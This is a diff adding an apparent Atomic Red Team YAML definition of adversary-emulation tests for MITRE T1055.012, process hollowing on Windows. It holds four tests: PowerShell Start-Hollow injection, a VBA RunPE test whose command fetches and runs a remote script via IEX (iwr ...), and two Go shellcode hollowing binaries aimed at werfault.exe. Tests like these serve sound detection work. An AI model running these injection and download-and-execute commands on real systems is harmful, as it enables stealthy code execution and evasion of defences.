@@ -1,0 +1,110 @@
+technique_id: T1055.012
+name: 'Process Injection: Process Hollowing'
+platform: windows
+tests:
+- name: Process Hollowing using PowerShell
+  description: 'This test uses PowerShell to create a Hollow from a PE on disk with
+    explorer as the parent.
+
+    Credit to FuzzySecurity (https://github.com/FuzzySecurity/PowerShell-Suite/blob/master/Start-Hollow.ps1)'
+  command: '. "#{script_path}"
+
+    $ppid=Get-Process #{parent_process_name} | select -expand id
+
+    Start-Hollow -Sponsor "#{sponsor_binary_path}" -Hollow "#{hollow_binary_path}"
+    -ParentPID $ppid -Verbose
+
+    '
+  cleanup: 'Stop-Process -Name "#{spawnto_process_name}" -ErrorAction Ignore
+
+    '
+  input_arguments:
+    script_download_url:
+      description: Download url for Start-Hollow.ps1
+      type: string
+      default: https://raw.githubusercontent.com/FuzzySecurity/PowerShell-Suite/720d8fe82396faf74f2ca19a3fe99a5c262a14b9/Start-Hollow.ps1
+    script_path:
+      description: Path to Start-Hollow.ps1
+      type: path
+      default: PathToAtomicsFolder\T1055.012\src\Start-Hollow.ps1
+    hollow_binary_path:
+      description: Path of the binary to hollow (executable that will run inside the
+        sponsor)
+      type: string
+      default: C:\Windows\System32\cmd.exe
+    parent_process_name:
+      description: Name of the parent process
+      type: string
+      default: explorer
+    sponsor_binary_path:
+      description: Path of the sponsor binary (executable that will host the binary)
+      type: string
+      default: C:\Windows\System32\notepad.exe
+    spawnto_process_name:
+      description: Name of the process to spawn
+      type: string
+      default: notepad
+- name: RunPE via VBA
+  description: This module executes notepad.exe from within the WINWORD.EXE process
+  command: "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\n\
+    IEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\"\
+    \ -UseBasicParsing) \nInvoke-MalDoc -macroFile \"PathToAtomicsFolder\\T1055.012\\\
+    src\\T1055.012-macrocode.txt\" -officeProduct \"#{ms_product}\" -sub \"Exploit\"\
+    \n"
+  cleanup: ''
+  input_arguments:
+    ms_product:
+      description: Maldoc application Word
+      type: string
+      default: Word
+- name: Process Hollowing in Go using CreateProcessW WinAPI
+  description: 'Creates a process in a suspended state, executes shellcode to spawn
+    calc.exe in a child process, and then resumes the original process.
+
+    - PoC Credit: (https://github.com/Ne0nd0g/go-shellcode#createprocess)'
+  command: '$PathToAtomicsFolder\T1055.012\bin\x64\CreateProcess.exe -program "#{hollow_binary_path}"
+    -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    Stop-Process -Name "#{hollow_process_name}" -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    hollow_binary_path:
+      description: Path of the binary to hollow
+      type: string
+      default: C:\Windows\System32\werfault.exe
+    hollow_process_name:
+      description: Name of the process to hollow
+      type: string
+      default: werfault
+- name: Process Hollowing in Go using CreateProcessW and CreatePipe WinAPIs (T1055.012)
+  description: 'Create a process in a suspended state, execute shellcode to spawn
+    calc.exe in a child process, and then resume the original process.
+
+    This test uses the CreatePipe function to create an anonymous pipe that parent
+    and child processes can communicate over. This anonymous pipe
+
+    allows for the retrieval of output generated from executed shellcode.
+
+    - PoC Credit: (https://github.com/Ne0nd0g/go-shellcode#createprocesswithpipe)'
+  command: '$PathToAtomicsFolder\T1055.012\bin\x64\CreateProcessWithPipe.exe -program
+    "#{hollow_binary_path}" -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    Stop-Process -Name "#{hollow_process_name}" -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    hollow_binary_path:
+      description: Path of the binary to hollow
+      type: string
+      default: C:\Windows\System32\werfault.exe
+    hollow_process_name:
+      description: Name of the process to hollow
+      type: string
+      default: werfault
